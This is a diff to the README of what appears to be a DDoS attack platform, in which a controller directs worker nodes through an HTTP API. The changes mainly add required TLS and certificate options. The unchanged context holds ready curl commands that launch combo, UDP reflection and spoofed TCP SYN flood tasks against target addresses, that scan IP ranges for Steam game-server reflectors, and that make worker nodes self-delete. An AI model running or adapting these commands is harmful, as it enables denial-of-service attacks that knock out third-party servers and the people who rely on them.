@@ -76,14 +76,14 @@ Admin Token:  a1b2c3d4e5f6...  ← use this to login to dashboard
 Worker Token: 7890abcdef12...  ← give this to worker nodes
 ```
 
-Open `http://<controller-ip>:8080`, login with **Admin Token**.
+Open `https://<controller-host>:8080` using a hostname or IP covered by the TLS certificate, then log in with the **Admin Token**.
 `/pool` — manage reflector pools (Steam auto-import + manual add).
 
 ### 3. Start Workers
 
 ```bash
-# Minimal startup (recommended)
-./worker -c <controller-ip>:9090 -token <worker-token>
+# TLS controller with a publicly trusted certificate
+./worker -c <controller-domain>:9090 -token <worker-token>
 
 # With L7 proxy support
 ./worker -c <controller-ip>:9090 -token <worker-token> -proxy
@@ -94,6 +94,22 @@ Open `http://<controller-ip>:8080`, login with **Admin Token**.
 # Install as system service (auto-start)
 sudo ./worker -c <controller-ip>:9090 -token <worker-token> -install
 ```
+
+The Controller requires a valid certificate and key at `data/cert/server.crt` and
+`data/cert/server.key` under its working directory. Open the dashboard over HTTPS.
+Quick Deploy uses the worker's system trust store. Use a controller hostname covered
+by the certificate, with all DNS addresses matching the controller's detected public IP.
+
+For private PKI, install the issuing root CA on each worker host or pass
+`-controller-ca /path/to/root-ca.pem`. Keep that CA trusted across leaf renewals.
+Migrate workers using `-controller-cert-sha256` to CA-based trust before renewing the
+leaf certificate. On Linux, reload the certificate with `SIGHUP` after writing the new
+certificate and key. A rejected reload retains the previous certificate. The worker's
+`-allow-plaintext` flag is only for connections to older controllers.
+
+> **blackout-lw nodes still speak plaintext HTTP.** A TLS-only controller therefore
+> requires a TLS-terminating path in front of `/api/lw/*` (or a future lw build with TLS
+> support). The Go worker supports TLS verification since v1.4.2; the Rust worker does not.
 
 **Worker auto-detects:**
 - WAN IP and generates ID (e.g., `1-2-3-4-node1`)
@@ -108,6 +124,9 @@ sudo ./worker -c <controller-ip>:9090 -token <worker-token> -install
 - `-install` — Install as systemd/Windows service (optional)
 - `-daemon` — Run in background without nohup (optional, for non-root users; log `data/worker.log`, pid `data/worker.pid`)
 - `-http-port` — Controller HTTP port (default 8080; required when the controller listens on a non-default HTTP port)
+- `-controller-ca` — PEM CA certificate for controller TLS
+- `-controller-cert-sha256` — Pin the controller TLS leaf certificate fingerprint (64 hex digits)
+- `-allow-plaintext` — Explicit opt-in for controllers without TLS (cannot be used with CA or pin)
 
 **Default behavior:**
 - Bandwidth: unlimited, auto-throttled when controller disconnects
@@ -395,7 +414,7 @@ Cloudflare settings that match this setup:
 
 ```bash
 # Create combo attack task
-curl -X POST http://localhost:8080/api/tasks \
+curl -X POST https://localhost:8080/api/tasks \
   -H "Authorization: Bearer <admin-token>" \
   -H "Content-Type: application/json" \
   -d '{"target":"1.2.3.4:27015","method":"combo","duration":60,
@@ -406,73 +425,73 @@ curl -X POST http://localhost:8080/api/tasks \
        ]}'
 
 # Create single attack task
-curl -X POST http://localhost:8080/api/tasks \
+curl -X POST https://localhost:8080/api/tasks \
   -H "Authorization: Bearer <admin-token>" \
   -H "Content-Type: application/json" \
   -d '{"target":"1.2.3.4:27015","method":"vse","duration":60,"threads":20}'
 
 # Attack with selected workers only (empty = all online nodes)
-curl -X POST http://localhost:8080/api/tasks \
+curl -X POST https://localhost:8080/api/tasks \
   -H "Authorization: Bearer <admin-token>" \
   -H "Content-Type: application/json" \
   -d '{"target":"1.2.3.4:27015","method":"udp_stdhex","duration":60,"threads":20,
        "workers":["1-2-3-4-node1","5-6-7-8-node1"]}'
 
 # Kick a node (stops attacks, self-deletes, prevents auto-restart)
-curl -X POST http://localhost:8080/api/nodes/1-2-3-4-node1/kick \
+curl -X POST https://localhost:8080/api/nodes/1-2-3-4-node1/kick \
   -H "Authorization: Bearer <admin-token>"
 
 # Undo a kick (before the worker exits)
-curl -X DELETE http://localhost:8080/api/nodes/1-2-3-4-node1/kick \
+curl -X DELETE https://localhost:8080/api/nodes/1-2-3-4-node1/kick \
   -H "Authorization: Bearer <admin-token>"
 
 # Check for updates (version diff + release notes + links)
-curl http://localhost:8080/api/update/check \
+curl https://localhost:8080/api/update/check \
   -H "Authorization: Bearer <admin-token>"
 
 # Set GitHub token (5000 req/h + version list)
-curl -X PUT http://localhost:8080/api/update/token \
+curl -X PUT https://localhost:8080/api/update/token \
   -H "Authorization: Bearer <admin-token>" \
   -H "Content-Type: application/json" \
   -d '{"token":"ghp_..."}'
 
 # Upgrade everything (workers first, then controller) to a specific version
-curl -X POST "http://localhost:8080/api/update/all?version=v1.4.0" \
+curl -X POST "https://localhost:8080/api/update/all?version=v1.4.0" \
   -H "Authorization: Bearer <admin-token>"
 
 # Create TCP SYN spoof attack (Linux only)
-curl -X POST http://localhost:8080/api/tasks \
+curl -X POST https://localhost:8080/api/tasks \
   -H "Authorization: Bearer <admin-token>" \
   -H "Content-Type: application/json" \
   -d '{"target":"1.2.3.4:27015","method":"tcp_syn_spoof","duration":60,"threads":200}'
 
 # Scan single IP
-curl -X POST http://localhost:8080/api/scan \
+curl -X POST https://localhost:8080/api/scan \
   -H "Authorization: Bearer <admin-token>" \
   -H "Content-Type: application/json" \
   -d '{"ip":"202.189.4.160","port":27015}'
 
 # Scan IP range
-curl -X POST http://localhost:8080/api/scan \
+curl -X POST https://localhost:8080/api/scan \
   -H "Authorization: Bearer <admin-token>" \
   -H "Content-Type: application/json" \
   -d '{"start_ip":"192.168.1.1","end_ip":"192.168.1.254","port":27015,"concurrency":50}'
 
 # List pools
-curl http://localhost:8080/api/pools -H "Authorization: Bearer <admin-token>"
+curl https://localhost:8080/api/pools -H "Authorization: Bearer <admin-token>"
 
 # Force Steam refresh for a game
-curl -X POST http://localhost:8080/api/pools/ark/refresh \
+curl -X POST https://localhost:8080/api/pools/ark/refresh \
   -H "Authorization: Bearer <admin-token>"
 
 # Add manual entries (auto-scanned)
-curl -X POST http://localhost:8080/api/pools/other/add \
+curl -X POST https://localhost:8080/api/pools/other/add \
   -H "Authorization: Bearer <admin-token>" \
   -H "Content-Type: application/json" \
   -d '["1.2.3.4:27015","5.6.7.8:27016"]'
 
 # Check reflector pool version (for cache)
-curl http://localhost:8080/api/reflectors/version \
+curl https://localhost:8080/api/reflectors/version \
   -H "Authorization: Bearer <admin-token>"
 ```
 
@@ -507,7 +526,7 @@ ds/
 │   │   ├── self_update_windows.go # spawn restart (Windows)
 │   │   ├── shodan.go         # Shodan API DNS discovery integration
 │   │   ├── spoof_probe.go    # UDP spoof probe listener + per-IP spoof cache
-│   │   └── tls.go            # Optional TLS certificate loading + protocol sniffing
+│   │   └── tls.go            # Required TLS certificates and validated reload
 │   ├── worker/
 │   │   ├── worker.go         # gRPC client + task runner + auto-start + kick
 │   │   ├── update.go         # Cloud self-update (download/verify/replace/restart)
